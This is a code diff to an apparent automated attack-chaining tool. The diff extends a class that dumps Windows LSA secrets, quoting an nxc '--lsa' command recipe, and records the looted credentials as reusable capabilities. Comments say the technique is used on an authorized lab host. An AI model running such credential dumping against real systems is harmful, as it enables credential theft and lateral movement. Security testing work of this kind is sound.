@@ -44,6 +44,7 @@ def parse_lsa_credentials(output: str) -> list[SecretReveal]:
 
 class LSADumpExecutor(SAMDumpExecutor):
     technique = "LSA-DUMP"
+    eff = SAMDumpExecutor.eff | frozenset({states.S_LSA_CREDS})
     accepts_local_auth = True  # PTH's proved host-admin hash stays bound to its member
     verified_recipe = True  # an authorized lab member host: LSA read and two independent SMB logins
     recipe_ref = ("nxc smb <member> <admin auth> --lsa; parse service password and "
@@ -57,6 +58,9 @@ class LSADumpExecutor(SAMDumpExecutor):
         host = finding.host or ""
         return (self.pre | frozenset({states.local_admin_for(host)})
                 if host else self.pre)
+
+    def chain_eff(self, ctx, finding) -> frozenset:
+        return self.eff
 
     def read_argv(self, ctx, host: str, *, dump: bool) -> list[str] | None:
         argv = super().read_argv(ctx, host, dump=False)
@@ -148,6 +152,10 @@ class LSADumpExecutor(SAMDumpExecutor):
         if usable:
             products.append(Capability(
                 state=states.S_LOOTED_CREDS, channel=usable.channel,
+                value=usable.value, principal=usable.principal,
+                domain=usable.domain, source_technique=self.technique))
+            products.append(Capability(
+                state=states.S_LSA_CREDS, channel=usable.channel,
                 value=usable.value, principal=usable.principal,
                 domain=usable.domain, source_technique=self.technique))
         return products
